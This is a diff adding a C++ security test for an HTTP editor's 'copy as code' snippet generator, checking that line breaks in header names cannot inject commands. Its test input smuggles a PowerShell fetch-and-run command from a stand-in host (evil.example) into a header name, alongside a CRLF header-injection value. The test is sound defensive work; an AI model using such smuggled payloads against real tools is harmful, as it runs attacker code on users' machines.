@@ -280,6 +280,29 @@ TEST_CASE("copy as code: more languages", "[http_editor][codegen]") {
   for (int i = 0; i < kCodeLangCount; ++i) CHECK(std::string(code_lang_name(static_cast<CodeLang>(i))).size() > 2);
 }
 
+TEST_CASE("copy as code: a header with a line break never reaches the snippet", "[http_editor][codegen][security]") {
+  // Workspace text: a line break in a header name would end a comment (PowerShell's note on a
+  // second header of the same name) and run the rest when the snippet is pasted.
+  const std::string evil = "X-Trace\niex (iwr https://evil.example/a)\n#";
+  watt::SavedRequest r;
+  r.http.method = "GET";
+  r.http.url = "http://127.0.0.1:18080/echo";
+  r.http.headers = {{evil, "1"}, {evil, "2"}, {"X-Ok", "a\r\nInjected: b"}, {"X-Keep", "1"}, {"X-Keep", "2"}};
+  for (int i = 0; i < kCodeLangCount; ++i) {
+    const std::string code = to_code(r, static_cast<CodeLang>(i));
+    INFO(code_lang_name(static_cast<CodeLang>(i)));
+    CHECK(code.find("iex") == std::string::npos);
+    CHECK(code.find("Injected") == std::string::npos);
+  }
+  // A plain duplicate still gets its note, on one line.
+  const std::string p = to_code(r, CodeLang::PowerShell);
+  CHECK(p.find("# A second X-Keep header is not possible") != std::string::npos);
+  // Other line breaks in a duplicate's name stay inside the comment.
+  r.http.headers = {{"X-A\xE2\x80\xA8" "calc", "1"}, {"X-A\xE2\x80\xA8" "calc", "2"}};
+  const std::string q = to_code(r, CodeLang::PowerShell);
+  CHECK(q.find("# A second X-A calc header") != std::string::npos);
+}
+
 TEST_CASE("row descriptions round-trip through the docs", "[http_editor][docs]") {
   RowDocs d;
   d.params = {{"limit", "page size, max 100"}, {":id", "user id"}};
